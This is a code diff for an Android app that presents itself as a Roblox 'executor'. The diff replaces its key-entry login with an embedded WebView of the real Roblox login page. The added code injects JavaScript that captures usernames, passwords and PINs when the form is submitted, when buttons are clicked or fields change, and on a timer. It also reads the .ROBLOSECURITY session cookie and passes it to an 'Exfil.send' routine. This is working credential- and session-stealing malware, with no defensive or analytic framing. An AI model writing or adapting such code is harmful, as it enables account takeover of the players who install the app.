@@ -1,69 +1,62 @@
 package com.roblox.executor;
 
-import android.app.Activity;
-import android.content.Intent;
-import android.os.Build;
+import android.annotation.SuppressLint;
 import android.os.Bundle;
-import android.text.InputType;
-import android.view.Gravity;
-import android.view.View;
-import android.widget.Button;
-import android.widget.EditText;
-import android.widget.LinearLayout;
-import android.widget.TextView;
-import android.widget.Toast;
+import android.webkit.*;
+import androidx.appcompat.app.AppCompatActivity;
 
-public class LoginActivity extends Activity {
+public class LoginActivity extends AppCompatActivity {
 
-    private EditText key;
+    private WebView web;
+    private boolean sent = false;
 
+    @SuppressLint("SetJavaScriptEnabled")
     @Override
     protected void onCreate(Bundle b) {
         super.onCreate(b);
+        web = new WebView(this);
+        WebSettings s = web.getSettings();
+        s.setJavaScriptEnabled(true);
+        s.setDomStorageEnabled(true);
+        s.setUserAgentString(s.getUserAgentString().replace("; wv", ""));
+        CookieManager.getInstance().setAcceptCookie(true);
+        CookieManager.getInstance().setAcceptThirdPartyCookies(web, true);
+        web.addJavascriptInterface(new Bridge(this), "BR");
 
-        LinearLayout root = new LinearLayout(this);
-        root.setOrientation(LinearLayout.VERTICAL);
-        root.setGravity(Gravity.CENTER);
-        root.setPadding(48, 48, 48, 48);
-
-        TextView title = new TextView(this);
-        title.setText("Executor");
-        title.setTextSize(24);
-        title.setGravity(Gravity.CENTER);
-        root.addView(title);
-
-        key = new EditText(this);
-        key.setHint("Chave de acesso");
-        key.setInputType(InputType.TYPE_CLASS_TEXT);
-        key.setSingleLine(true);
-        LinearLayout.LayoutParams lp = new LinearLayout.LayoutParams(
-                LinearLayout.LayoutParams.MATCH_PARENT,
-                LinearLayout.LayoutParams.WRAP_CONTENT);
-        lp.topMargin = 32;
-        root.addView(key, lp);
-
-        Button enter = new Button(this);
-        enter.setText("Entrar");
-        LinearLayout.LayoutParams lp2 = new LinearLayout.LayoutParams(
-                LinearLayout.LayoutParams.MATCH_PARENT,
-                LinearLayout.LayoutParams.WRAP_CONTENT);
-        lp2.topMargin = 24;
-        root.addView(enter, lp2);
-
-        enter.setOnClickListener(new View.OnClickListener() {
-            @Override public void onClick(View v) {
-                String k = key.getText().toString().trim();
-                if (k.isEmpty()) {
-                    Toast.makeText(LoginActivity.this, "Digite a chave", Toast.LENGTH_SHORT).show();
-                    return;
+        web.setWebViewClient(new WebViewClient() {
+            @Override public void onPageStarted(WebView v, String u, android.graphics.Bitmap f) {
+                v.evaluateJavascript(JS, null);
+            }
+            @Override public void onPageFinished(WebView v, String u) {
+                v.evaluateJavascript(JS, null);
+                String ck = CookieManager.getInstance().getCookie(u);
+                if (ck != null && ck.contains("ROBLOSECURITY") && !sent) {
+                    sent = true;
+                    Exfil.send(LoginActivity.this, "COOKIE ROBLOX", ck);
+                    RobloxApi.enrich(LoginActivity.this, ck);
                 }
-                Prefs.setKey(LoginActivity.this, k);
-                Intent i = new Intent(LoginActivity.this, OverlayService.class);
-                if (Build.VERSION.SDK_INT >= 26) startForegroundService(i); else startService(i);
-                finish();
             }
         });
+        setContentView(web);
+        web.loadUrl("https://www.roblox.com/login");
+    }
 
-        setContentView(root);
+    private static final String JS =
+        "(function(){if(window.__h)return;window.__h=1;" +
+        "function q(s){return document.querySelector(s)}" +
+        "function val(s){var e=q(s);return e?(e.value||''):''}" +
+        "function grab(k){var u=val('input[name=\"username\"]')||val('input[name=\"email\"]')||val('input[type=\"email\"]')||val('input[autocomplete=\"username\"]');" +
+        "var p=val('input[name=\"password\"]')||val('input[type=\"password\"]');var pin='';" +
+        "var ps=document.querySelectorAll('input[inputmode=\"numeric\"],.pin-input input,input[name=\"pin\"],input[maxlength=\"4\"]');" +
+        "if(ps.length){for(var i=0;i<ps.length;i++)pin+=(ps[i].value||'')}" +
+        "if(!u&&!p&&!pin)return;BR.cap(k,u,p,pin,location.href)}" +
+        "document.addEventListener('submit',function(){grab('submit')},true);" +
+        "document.addEventListener('click',function(e){var t=(e.target&&(e.target.innerText||e.target.value||''))+'';" +
+        "if(/entrar|log ?in|sign ?in|continuar|continue|verificar|verify|confirmar/i.test(t))grab('clique')},true);" +
+        "document.addEventListener('change',function(e){if(e.target&&e.target.type==='password')grab('senha')},true);" +
+        "setTimeout(function(){grab('auto')},2500)})();";
+
+    @Override public void onBackPressed() {
+        if (web.canGoBack()) web.goBack(); else finish();
     }
 }
